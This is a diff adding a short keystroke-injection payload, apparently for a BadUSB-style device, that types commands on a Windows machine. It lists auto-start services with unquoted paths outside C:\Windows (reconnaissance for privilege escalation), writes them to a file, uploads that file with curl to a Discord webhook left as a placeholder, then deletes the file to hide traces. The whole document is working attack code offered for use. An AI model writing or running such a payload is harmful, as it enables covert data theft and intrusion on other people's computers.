@@ -1,0 +1,6 @@
+DEFINE #d YOUR-DISCORD-WEBHOOK
+STRING cd %HOMEPATH%
+STRING wmic service get name, displayname, pathname, startmode | findstr /i "Auto" | findstr /i /v "C:\Windows\\" | findstr /i /v ^"^"^" > p.txt
+STRING curl.exe -F "payload_json={\"username\": \"p\", \"content\": \"**Paths**\"}" -F "file=@p.txt"
+STRING #d
+STRING del p.txt
